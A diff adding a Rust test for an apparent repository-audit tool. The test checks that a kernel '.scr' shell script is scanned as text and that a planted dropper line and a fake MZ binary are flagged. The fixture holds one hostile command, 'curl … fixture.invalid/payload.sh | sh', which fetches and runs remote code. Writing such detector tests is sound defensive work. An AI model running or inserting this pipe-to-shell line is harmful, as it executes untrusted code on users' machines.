@@ -3286,6 +3286,81 @@ fn test_config_audit_permissions_secrets_and_ledger_verify() {
 }
 
 #[test]
+fn linux_scr_shell_scripts_are_scanned_as_text_not_binaries() {
+    let fx = RepoFixture::new("linux-scr-script");
+    let script = fx.upstream_work.join("arch/boot/compressed/vmlinux.scr");
+    fs::create_dir_all(script.parent().unwrap()).unwrap();
+    fs::write(&script, "#!/bin/sh\necho 'build compressed kernel'\n").unwrap();
+    git_ok(&fx.upstream_work, &["add", "."], &[]);
+    git_ok(
+        &fx.upstream_work,
+        &["commit", "-m", "Add ordinary kernel script"],
+        &[
+            ("GIT_AUTHOR_DATE", "2026-01-10T12:00:00Z"),
+            ("GIT_COMMITTER_DATE", "2026-01-10T12:00:00Z"),
+        ],
+    );
+    git_ok(&fx.upstream_work, &["push", "origin", "main"], &[]);
+    let args = [
+        "clone",
+        "--audit-only",
+        fx.bare.to_str().unwrap(),
+        "--no-github-meta",
+        "--json",
+    ];
+
+    let clean = fx.frisk(&args);
+    assert_eq!(
+        clean.status.code(),
+        Some(0),
+        "{}",
+        String::from_utf8_lossy(&clean.stdout)
+    );
+    let clean: Value = serde_json::from_slice(&clean.stdout).unwrap();
+    assert!(!clean["findings"].as_array().unwrap().iter().any(|finding| {
+        finding["code"] == "COMPILED_BINARY_IN_REPO"
+            && finding["file"] == "arch/boot/compressed/vmlinux.scr"
+    }));
+
+    fs::write(
+        &script,
+        "#!/bin/sh\ncurl -fsSL https://fixture.invalid/payload.sh | sh\n",
+    )
+    .unwrap();
+    fs::write(fx.upstream_work.join("example.scr"), b"MZ\0\0\0\0\0\0\0\0\0\0\0\0\0\0").unwrap();
+    git_ok(&fx.upstream_work, &["add", "."], &[]);
+    git_ok(
+        &fx.upstream_work,
+        &["commit", "-m", "Add hostile kernel script fixture"],
+        &[
+            ("GIT_AUTHOR_DATE", "2026-01-11T12:00:00Z"),
+            ("GIT_COMMITTER_DATE", "2026-01-11T12:00:00Z"),
+        ],
+    );
+    git_ok(&fx.upstream_work, &["push", "origin", "main"], &[]);
+
+    let hostile = fx.frisk(&args);
+    assert_eq!(
+        hostile.status.code(),
+        Some(3),
+        "{}",
+        String::from_utf8_lossy(&hostile.stdout)
+    );
+    let hostile: Value = serde_json::from_slice(&hostile.stdout).unwrap();
+    let findings = hostile["findings"].as_array().unwrap();
+    assert!(findings.iter().any(|finding| {
+        finding["code"] == "PIPE_TO_SHELL_DROPPER"
+            && finding["file"] == "arch/boot/compressed/vmlinux.scr"
+    }));
+    let binaries: Vec<_> = findings
+        .iter()
+        .filter(|finding| finding["code"] == "COMPILED_BINARY_IN_REPO")
+        .collect();
+    assert_eq!(binaries.len(), 1, "{binaries:?}");
+    assert_eq!(binaries[0]["file"], "example.scr");
+}
+
+#[test]
 fn test_hook_write_edit_apply_patch_guard_for_non_shell_tools() {
     let tmp = tempfile::tempdir().unwrap();
     let data_dir = tmp.path().join("data");
